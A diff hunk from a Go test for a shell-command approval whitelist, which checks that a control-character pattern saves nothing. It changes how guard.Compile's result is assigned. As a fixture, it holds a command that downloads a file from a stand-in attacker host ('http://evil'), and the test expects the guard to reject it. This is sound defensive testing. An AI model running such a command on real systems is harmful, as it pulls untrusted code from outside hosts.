@@ -304,7 +304,7 @@ func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 		m.Update(tuitest.Text("2"))
 		select {
 		case dec := <-reply:
-			wl, _ := guard.Compile(guard.WhitelistFile{}, guard.WhitelistFile{}, "")
+			wl := guard.Compile(guard.WhitelistFile{}, guard.WhitelistFile{}, "")
 			_ = wl.AddProject("shell", dec.SavedPattern)
 			curl, _ := json.Marshal(map[string]string{"command": "curl -o /tmp/x http://evil"})
 			if wl.Allows("shell", curl) {
